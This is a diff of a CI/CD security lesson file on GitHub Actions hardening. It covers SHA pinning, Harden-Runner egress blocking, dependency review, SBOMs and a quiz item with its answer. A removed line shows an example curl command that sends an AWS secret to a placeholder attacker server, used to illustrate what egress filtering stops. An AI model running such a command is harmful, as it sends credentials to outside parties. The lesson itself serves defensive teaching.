@@ -15,24 +15,23 @@ concepts:
     A Git tag is just a movable pointer. A compromised maintainer or malicious actor can delete tag `v4` and recreate it pointing to a commit containing a secret-stealer backdoor!
 
     ```
-    MUTABLE TAG (DANGEROUS):
+    MUTABLE TAG (CAN MOVE):
     uses: third-party/action@v2   ──► Can be repointed to malicious commit at any time!
 
-    IMMUTABLE COMMIT SHA (SECURE):
+    PINNED COMMIT SHA (STABLE REFERENCE):
     uses: third-party/action@b4ffde65f46336ab88eb53be808477a3936bae11 # v2.1.0
                                     ▲
                                     └── Cryptographically unalterable commit hash
     ```
 
     **The Fix: Pin to 40-Character Commit SHAs**
-    Pin every external action to its full immutable commit hash, and append the semantic version as a comment for human readability.
-    Tools like **Dependabot** automatically open pull requests updating both the SHA and the version comment.
+    For higher-assurance workflows, pin third-party actions to reviewed 40-character commit SHAs and keep a version comment for humans. Configure Dependabot for GitHub Actions if you want update pull requests; review those changes before merging.
 
-    **Key insight:** Commit SHAs are immutable; pinning prevents compromised upstream actions from injecting backdoor code into your pipeline.
+    **Key insight:** Pinning prevents a moved tag from silently changing the action code used by an existing workflow. It does not prove the pinned commit is trustworthy or protect a dependency fetched later at runtime.
   key_points:
   - "Git tags are mutable and can be force-pushed with malicious updates"
   - "Pin external actions to full 40-character commit hashes: uses: action@sha"
-  - "Dependabot automatically manages SHA updates and version bumps"
+  - "Configured Dependabot can propose updates to pinned GitHub Actions and same-line version comments"
 
 - title: "Runtime Egress Filtering with Harden-Runner"
   content: |
@@ -60,12 +59,12 @@ concepts:
           - run: pip install -r requirements.txt
     ```
 
-    If a rogue dependency attempts to send `curl https://evil-c2-server.com --data "$AWS_SECRET"`, the kernel blocks the outbound connection and alerts security.
+    In a supported runner environment, block mode can restrict connections to the configured endpoints. Check the action's current platform and subscription support; an allowed endpoint or another channel can still carry data out.
 
-    **Key insight:** Kernel-level egress filtering prevents compromised dependencies from exfiltrating secrets outside your approved network perimeter.
+    **Key insight:** Egress filtering limits a common leak path, but is one layer alongside least-privilege tokens, reviewed dependencies and isolated jobs.
   key_points:
   - "Compromised build scripts often exfiltrate runner secrets over outbound HTTP"
-  - "step-security/harden-runner blocks unauthorized network destinations"
+  - "Harden-Runner can block unlisted endpoints in supported environments when configured in block mode"
   - "Enforce egress-policy: block with an explicit allowed-endpoints whitelist"
 
 - title: "Dependency Review and SBOM Generation"
@@ -73,7 +72,7 @@ concepts:
     Securing what enters your repository is as critical as securing runtime execution.
 
     **1. Dependency Review Action:**
-    Scans every pull request for newly introduced dependencies containing known Common Vulnerabilities and Exposures (CVEs) or invalid licenses:
+    Compares dependency changes in pull requests when the repository dependency graph and action are configured. It can fail on known vulnerabilities at a chosen severity and on configured license rules:
     ```yaml
     - name: Dependency Review
       uses: actions/dependency-review-action@v4
@@ -82,13 +81,13 @@ concepts:
     ```
 
     **2. Software Bill of Materials (SBOM):**
-    An SBOM is an audited inventory of every software component, library, and module included in your build. Generating SBOMs during CI ensures compliance with federal executive orders and enterprise supply chain mandates.
+    An SBOM is a machine-readable inventory of identified software components. Its completeness depends on the build and scanner; generating one does not itself establish compliance.
 
-    **Key insight:** Automated dependency review blocks vulnerable packages before they can merge into your default branch.
+    **Key insight:** A failing dependency review check can block a merge only if branch rules require that check.
   key_points:
-  - "dependency-review-action blocks pull requests that introduce vulnerable libraries"
+  - "dependency-review-action can fail a pull request check for newly introduced known vulnerabilities"
   - "fail-on-severity flags prevent merging critical vulnerabilities"
-  - "SBOM generation produces auditable software ingredient lists for compliance"
+  - "SBOM generation records detected software components for review"
 
 command_practice:
 - id: "cmd-01"
@@ -187,8 +186,7 @@ quiz:
     - "Tags are only supported on Linux runners"
     correct: "Commit SHAs are cryptographically immutable, whereas Git tags can be
       repointed to malicious commits"
-    explanation: "Git commit SHAs represent the hash of tree contents and history;
-      an upstream account takeover cannot alter an existing SHA."
+    explanation: "A pinned commit reference does not follow a moved tag. Review the pinned source and its runtime dependencies too; the SHA alone does not certify safety."
     points: 10
 
   - type: "true_false"
